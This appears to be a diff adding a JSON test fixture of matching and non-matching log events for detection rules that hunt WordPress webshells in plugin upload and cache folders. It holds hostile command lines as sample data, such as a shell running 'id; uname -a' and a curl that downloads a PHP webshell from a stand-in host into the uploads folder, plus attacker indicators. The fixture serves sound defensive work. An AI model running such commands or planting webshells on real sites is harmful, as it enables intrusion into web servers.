@@ -1,0 +1,323 @@
+{
+  "H1": {
+    "hit": [
+      {
+        "name": "Ninja Forms temporary folder",
+        "events": [
+          {
+            "_index": "logs-nginx.access-*",
+            "host.name": "web01",
+            "source.ip": "203.0.113.9",
+            "http.request.method": "GET",
+            "http.response.status_code": 200,
+            "url.path": "/wp-content/uploads/ninja-forms/tmp/mut1.PHTML"
+          }
+        ]
+      },
+      {
+        "name": "Contact Form 7 folder",
+        "events": [
+          {
+            "_index": "logs-nginx.access-*",
+            "host.name": "web01",
+            "source.ip": "203.0.113.9",
+            "http.request.method": "GET",
+            "http.response.status_code": 200,
+            "url.path": "/wp-content/uploads/wp_dndcf7_uploads/wpcf7-files/2mg-jg6jwx-β.php"
+          }
+        ]
+      },
+      {
+        "name": "Podlove cache",
+        "events": [
+          {
+            "_index": "logs-nginx.access-*",
+            "host.name": "web01",
+            "source.ip": "203.0.113.9",
+            "http.request.method": "GET",
+            "http.response.status_code": 200,
+            "url.path": "/wp-content/cache/podlove/6e/48bb2baca9cd4c50cb9cc5c94a5656/2mgljpdh_original.php"
+          }
+        ]
+      }
+    ],
+    "miss": [
+      {
+        "name": "images, index file and normal pages",
+        "events": [
+          {
+            "_index": "logs-nginx.access-*",
+            "host.name": "web01",
+            "source.ip": "203.0.113.9",
+            "http.request.method": "GET",
+            "http.response.status_code": 200,
+            "url.path": "/wp-content/uploads/2026/12/photo.jpg"
+          },
+          {
+            "_index": "logs-nginx.access-*",
+            "host.name": "web01",
+            "source.ip": "203.0.113.9",
+            "http.request.method": "GET",
+            "http.response.status_code": 200,
+            "url.path": "/wp-content/uploads/index.php"
+          },
+          {
+            "_index": "logs-nginx.access-*",
+            "host.name": "web01",
+            "source.ip": "203.0.113.9",
+            "http.request.method": "GET",
+            "http.response.status_code": 200,
+            "url.path": "/wp-login.php"
+          },
+          {
+            "_index": "logs-nginx.access-*",
+            "host.name": "web01",
+            "source.ip": "203.0.113.9",
+            "http.request.method": "GET",
+            "http.response.status_code": 200,
+            "url.path": "/wp-content/plugins/forminator/forminator.php"
+          }
+        ]
+      },
+      {
+        "name": "scanner gets not found",
+        "esql_only": true,
+        "events": [
+          {
+            "_index": "logs-nginx.access-*",
+            "host.name": "web01",
+            "source.ip": "203.0.113.9",
+            "http.request.method": "GET",
+            "http.response.status_code": 404,
+            "url.path": "/wp-content/uploads/2mg.php"
+          }
+        ]
+      }
+    ]
+  },
+  "H2": {
+    "hit": [
+      {
+        "name": "htaccess then webshell",
+        "events": [
+          {
+            "_index": "logs-endpoint.events.file-*",
+            "host.name": "web01",
+            "event.action": "creation",
+            "process.name": "php-fpm",
+            "file.path": "/var/www/html/wp-content/uploads/wp_dndcf7_uploads/wpcf7-files/.htaccess"
+          },
+          {
+            "_index": "logs-endpoint.events.file-*",
+            "host.name": "web01",
+            "event.action": "creation",
+            "process.name": "php-fpm",
+            "file.path": "/var/www/html/wp-content/uploads/wp_dndcf7_uploads/wpcf7-files/2mg_pad.-β.php"
+          }
+        ]
+      },
+      {
+        "name": "stable copy seen by file integrity monitoring",
+        "events": [
+          {
+            "_index": "logs-fim.event-*",
+            "host.name": "web01",
+            "event.action": "created",
+            "process.name": "php-fpm",
+            "file.path": "/var/www/html/wp-content/2mg-jg6jwx-β.php"
+          }
+        ]
+      },
+      {
+        "name": "random name in wp-content",
+        "esql_only": true,
+        "events": [
+          {
+            "_index": "logs-endpoint.events.file-*",
+            "host.name": "web01",
+            "event.action": "creation",
+            "process.name": "php-fpm",
+            "file.path": "/var/www/html/wp-content/ourdhc2.php"
+          }
+        ]
+      }
+    ],
+    "miss": [
+      {
+        "name": "media upload, placeholder and cache drop-in",
+        "events": [
+          {
+            "_index": "logs-endpoint.events.file-*",
+            "host.name": "web01",
+            "event.action": "creation",
+            "process.name": "php-fpm",
+            "file.path": "/var/www/html/wp-content/uploads/2026/12/photo.jpg"
+          },
+          {
+            "_index": "logs-endpoint.events.file-*",
+            "host.name": "web01",
+            "event.action": "creation",
+            "process.name": "php-fpm",
+            "file.path": "/var/www/html/wp-content/uploads/forminator/index.php"
+          },
+          {
+            "_index": "logs-endpoint.events.file-*",
+            "host.name": "web01",
+            "event.action": "creation",
+            "process.name": "php-fpm",
+            "file.path": "/var/www/html/wp-content/object-cache.php"
+          },
+          {
+            "_index": "logs-endpoint.events.file-*",
+            "host.name": "web01",
+            "event.action": "creation",
+            "process.name": "php-fpm",
+            "file.path": "/var/www/html/wp-content/plugins/akismet/akismet.php"
+          }
+        ]
+      },
+      {
+        "name": "cleanup removes a script",
+        "events": [
+          {
+            "_index": "logs-endpoint.events.file-*",
+            "host.name": "web01",
+            "event.action": "deletion",
+            "process.name": "php-fpm",
+            "file.path": "/var/www/html/wp-content/uploads/ninja-forms/tmp/a.php"
+          }
+        ]
+      }
+    ]
+  },
+  "H3": {
+    "hit": [
+      {
+        "name": "host check",
+        "events": [
+          {
+            "_index": "logs-endpoint.events.process-*",
+            "host.name": "web01",
+            "user.name": "www-data",
+            "process.parent.name": "php-fpm8.2",
+            "process.parent.executable": "/usr/sbin/php-fpm8.2",
+            "process.name": "sh",
+            "process.executable": "/usr/bin/sh",
+            "process.command_line": "sh -c id; uname -a"
+          }
+        ]
+      },
+      {
+        "name": "webshell download",
+        "events": [
+          {
+            "_index": "logs-endpoint.events.process-*",
+            "host.name": "web01",
+            "user.name": "www-data",
+            "process.parent.name": "apache2",
+            "process.parent.executable": "/usr/sbin/apache2",
+            "process.name": "sh",
+            "process.executable": "/usr/bin/sh",
+            "process.command_line": "sh -c curl -s http://files.test/2mg.php -o /var/www/html/wp-content/uploads/2mg.php"
+          }
+        ]
+      }
+    ],
+    "miss": [
+      {
+        "name": "image tool started by PHP",
+        "events": [
+          {
+            "_index": "logs-endpoint.events.process-*",
+            "host.name": "web01",
+            "user.name": "www-data",
+            "process.parent.name": "php-fpm8.2",
+            "process.parent.executable": "/usr/sbin/php-fpm8.2",
+            "process.name": "sh",
+            "process.executable": "/usr/bin/sh",
+            "process.command_line": "sh -c convert in.png out.jpg"
+          }
+        ]
+      },
+      {
+        "name": "administrator checks the host",
+        "events": [
+          {
+            "_index": "logs-endpoint.events.process-*",
+            "host.name": "web01",
+            "user.name": "www-data",
+            "process.parent.name": "bash",
+            "process.parent.executable": "/usr/sbin/bash",
+            "process.name": "uname",
+            "process.executable": "/usr/bin/uname",
+            "process.command_line": "uname -a"
+          }
+        ]
+      }
+    ]
+  },
+  "H4": {
+    "hit": [
+      {
+        "name": "site downloads the webshell",
+        "events": [
+          {
+            "_index": "logs-endpoint.events.*-*",
+            "host.name": "web01",
+            "destination.ip": "@refang:103.69.197[.]44"
+          }
+        ]
+      },
+      {
+        "name": "scan request",
+        "events": [
+          {
+            "_index": "logs-nginx.access-*",
+            "host.name": "web01",
+            "source.ip": "@refang:103.69.197[.]43",
+            "url.path": "/",
+            "http.response.status_code": 200
+          }
+        ]
+      },
+      {
+        "name": "login page image",
+        "events": [
+          {
+            "_index": "logs-network_traffic.dns-*",
+            "host.name": "pc1",
+            "dns.question.name": "@refang:gabimaru[.]live"
+          }
+        ]
+      },
+      {
+        "name": "webshell on disk",
+        "events": [
+          {
+            "_index": "logs-fim.event-*",
+            "host.name": "web01",
+            "file.hash.sha256": "fb251ca7542ef8bd657cf4e4ce0051c6d8125b35bd2bb1530bd2e655bc357ced"
+          }
+        ]
+      }
+    ],
+    "miss": [
+      {
+        "name": "other address and domain",
+        "events": [
+          {
+            "_index": "logs-nginx.access-*",
+            "host.name": "web01",
+            "source.ip": "203.0.113.44",
+            "url.path": "/"
+          },
+          {
+            "_index": "logs-network_traffic.dns-*",
+            "host.name": "pc1",
+            "dns.question.name": "live.test"
+          }
+        ]
+      }
+    ]
+  }
+}
